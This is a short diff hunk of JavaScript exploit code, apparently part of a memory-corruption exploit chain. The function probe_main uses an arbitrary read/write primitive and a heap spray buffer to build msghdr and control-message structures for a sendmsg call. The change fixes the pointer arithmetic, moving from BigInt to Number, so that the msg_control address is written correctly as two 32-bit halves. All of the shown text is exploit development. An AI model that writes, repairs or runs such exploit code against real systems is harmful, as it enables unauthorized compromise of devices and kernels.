@@ -396,10 +396,11 @@ async function probe_main() {
           arw.view(spray_buf).setInt32(off + 8, 0, true);         // cmsg_type
 
           // msghdr: msg_control = spray_buf + off  (two 32-bit writes for 64-bit ptr)
+          // mem.alloc() returns a Number; use pure Number arithmetic to avoid BigInt mix.
           for (let i = 0; i < 56; i++) arw.view(msghdr).setUint8(i, 0);
-          const ctl_addr = spray_buf + BigInt(off);  // BigInt arithmetic
-          const lo32 = Number(ctl_addr & 0xFFFFFFFFn);
-          const hi32 = Number((ctl_addr >> 32n) & 0xFFFFFFFFn);
+          const ctl_addr = Number(spray_buf) + off;  // Number + Number (user addresses < 2^47)
+          const lo32 = ctl_addr >>> 0;                              // unsigned lower 32 bits
+          const hi32 = Math.floor(ctl_addr / 0x100000000) >>> 0;   // upper 32 bits
           arw.view(msghdr).setUint32(24, lo32, true);  // msg_control lo
           arw.view(msghdr).setUint32(28, hi32, true);  // msg_control hi
           arw.view(msghdr).setUint32(32, 0x70, true);  // msg_controllen
